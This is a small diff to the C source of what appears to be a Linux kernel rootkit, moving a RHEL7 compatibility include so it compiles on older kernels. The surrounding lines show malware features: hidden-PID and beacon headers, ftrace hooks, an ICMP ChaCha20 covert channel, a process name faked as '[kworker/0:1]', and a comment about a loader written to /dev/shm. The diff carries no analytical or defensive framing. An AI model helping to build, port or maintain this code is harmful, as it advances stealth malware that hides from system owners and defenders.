@@ -5,6 +5,10 @@
 #include "../include/hidden_pids.h"
 #include "../include/beacon.h"
 #include "../ftrace/hook_helper.h"
+/* 3.10 API shims (RHEL7) live in include/nch_portable.h so beacon.c shares
+ * the same get_random_u32()/nch_now_seconds() definitions. Must precede
+ * ktime_get_real_seconds() callers below. */
+#include "../include/nch_portable.h"
 
 /* from modules/icmp_chacha.c */
 extern void icmp_chacha20_xor(u8 *buf, size_t len,
@@ -35,10 +39,6 @@ static notrace bool icmp_id_matches(u16 id)
     return false;
 }
 #define PROC_NAME "[kworker/0:1]"
-
-/* 3.10 API shims (RHEL7) live in include/nch_portable.h so beacon.c shares
- * the same get_random_u32()/nch_now_seconds() definitions. */
-#include "../include/nch_portable.h"
 
 
 /* Loader embedded as byte array: written to a tmpfs file (/dev/shm, RAM),
